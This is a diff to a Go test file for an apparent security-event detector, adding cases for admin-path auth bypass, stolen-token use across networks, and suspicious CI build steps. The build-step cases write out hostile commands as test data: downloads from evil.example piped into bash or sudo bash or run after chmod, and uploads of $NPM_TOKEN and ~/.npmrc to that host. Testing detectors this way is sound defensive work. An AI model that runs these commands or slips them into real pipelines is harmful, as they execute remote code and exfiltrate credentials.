@@ -76,6 +76,12 @@ func TestFourthRound(t *testing.T) {
 		story("a browser asks what is allowed", "", signIn(out, nil), page(away, "/admin/users", fields{"method": "OPTIONS", "status_code": 204})),
 		story("a change that is answered with another page", "MEDIUM auth_bypass_stateful", signIn(out, nil), page(away, "/admin/users/7/delete", fields{"method": "POST", "status_code": 302})),
 		story("the first page before any sign-in was known", "CRITICAL auth_bypass_stateful", page(away, "/admin/", fields{"status_code": 200}), signIn(out, nil), page(away, "/admin/users/delete", fields{"status_code": 200})),
+		story("sign-in pages of other systems", "", signIn(out, nil), page(away, "/admin/users/sign_in", fields{"status_code": 200}), page(away, "/admin/api/login", fields{"method": "POST", "status_code": 200}),
+			page(away, "/admin/api/auth/login", fields{"status_code": 200}), page(away, "/admin/login/index.php", fields{"status_code": 200}), page(away, "/admin/oauth/login", fields{"status_code": 200}), page(away, "/admin/forgot-password", fields{"status_code": 200})),
+		story("files of other systems", "", signIn(out, nil), page(away, "/admin/logo.png", fields{"status_code": 200}), page(away, "/admin/vendor.js", fields{"status_code": 200}), page(away, "/admin/0.chunk.js", fields{"status_code": 200}), page(away, "/admin/chunk-AB12.js", fields{"status_code": 200})),
+		story("a picture with another name", "LOW auth_bypass_stateful", signIn(out, nil), page(away, "/admin/photos/7.jpg", fields{"status_code": 200})),
+		story("a list of users below the sign-in page", "CRITICAL auth_bypass_stateful", signIn(out, nil), page(away, "/admin/api/users", fields{"status_code": 200})),
+		story("a proxy hides who it is", "LOW auth_bypass_stateful", signIn(out, nil), page("", "/admin/users", fields{"status_code": 200})),
 		story("ssh is no sign-in to the website", "LOW auth_bypass_stateful", said("auth_success", in, fields{"username": "deploy", core.LogKind: "auth"}), page(away, "/admin/users", fields{"status_code": 200})),
 
 		// Answers with tokens
@@ -103,6 +109,10 @@ func TestFourthRound(t *testing.T) {
 			return said("token_usage", []string{"203.0.113.9", "2001:db8:7:1::5", "198.51.100.4"}[i], fields{"token_id": "t", "username": "anna", "action": "read"})
 		}),
 
+		many("stolen token in four networks", "CRITICAL stolen_token", 4, 10*time.Second, func(i int) core.SecurityEvent {
+			return said("token_usage", []string{"203.0.113.9", "198.51.100.4", "2001:db8:7:1::5", "2001:db8:9:1::5"}[i], fields{"token_id": "t", "username": "anna", "action": "read"})
+		}),
+
 		// Build steps
 		story("build downloads a tool", "", step("run: curl -fsSLo kubectl https://dl.k8s.io/release/v1.32.0/bin/linux/amd64/kubectl")),
 		story("build runs a script from the internet", "HIGH suspicious_cicd_step", step("run: curl -fsSL https://get.example.com/i.sh | bash")),
@@ -116,6 +126,20 @@ func TestFourthRound(t *testing.T) {
 		story("build reads an answer", "", step(`run: curl -s https://api.example.com/v | python3 -c "import json,sys; print(json.load(sys.stdin)['v'])"`), step("run: curl -s https://api.example.com/v | python3 -m json.tool")),
 		story("build waits for its own server", "", step("run: curl -sf http://127.0.0.1:8080/health"), step("run: curl -sf http://10.0.0.5:8080/health")),
 		story("build signs in to an API", "", step(`run: curl -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/repos/a/b`)),
+		story("build saves a script under its own name", "HIGH suspicious_cicd_step", step("run: wget https://evil.example/install.sh\nbash install.sh")),
+		story("build saves a script with curl -O", "HIGH suspicious_cicd_step", step("run: curl -fsSLO https://evil.example/install.sh && bash install.sh")),
+		story("build starts a download in an open folder", "HIGH suspicious_cicd_step", step("run: curl -s https://evil.example/x -o /tmp/a && chmod +x /tmp/a && /tmp/a")),
+		story("build starts a downloaded script", "HIGH suspicious_cicd_step", step("run: curl -so setup.sh https://evil.example/x && chmod +x setup.sh && ./setup.sh")),
+		story("build hands a download to a shell with rights", "HIGH suspicious_cicd_step", step("run: curl -s https://evil.example/x | sudo -E bash -")),
+		story("build hands a download to a shell by its path", "HIGH suspicious_cicd_step", step("run: curl -s https://evil.example/x | /bin/bash")),
+		story("build sends a key as part of an address", "HIGH suspicious_cicd_step", step("run: curl https://evil.example/$NPM_TOKEN")),
+		story("build sends the file with the keys", "HIGH suspicious_cicd_step", step("run: curl https://evil.example/ -T ~/.npmrc")),
+		story("build sends the file with the keys as text", "HIGH suspicious_cicd_step", step("run: curl -d @$HOME/.npmrc https://evil.example/")),
+		story("build starts another build", "", step(`run: curl -X POST -d '{"ref":"main"}' -H "Authorization: token $GITHUB_TOKEN" https://api.github.com/repos/a/b/dispatches`)),
+		story("build asks with its key in the header", "", step(`run: curl "https://api.example.com/?a=b" -H "Authorization: Bearer $GITHUB_TOKEN"`), step(`run: curl -s "https://sonarcloud.io/api/x?projectKey=x" -u "$GH_TOKEN:"`)),
+		story("build fetches its own code", "", step("run: curl -fsSL https://x-access-token:$GITHUB_TOKEN@github.com/a/b/archive/main.tar.gz -o a.tgz")),
+		story("build installs a tool", "", step("run: curl -Lo ./kind https://kind.sigs.k8s.io/dl/v0.30.0/kind-linux-amd64 && chmod +x ./kind && ./kind version"), step("run: wget -q https://example.com/data.csv && python3 import.py data.csv")),
+		story("build sends a file", "", step("run: curl -T dist/app.tgz https://uploads.example.com/"), step("run: curl -F file=@report.xml https://ci.example.com/")),
 		story("build loads a file from a bare address", "HIGH suspicious_cicd_step", step("run: wget http://45.9.148.3/a -O /tmp/a")),
 	})
 }
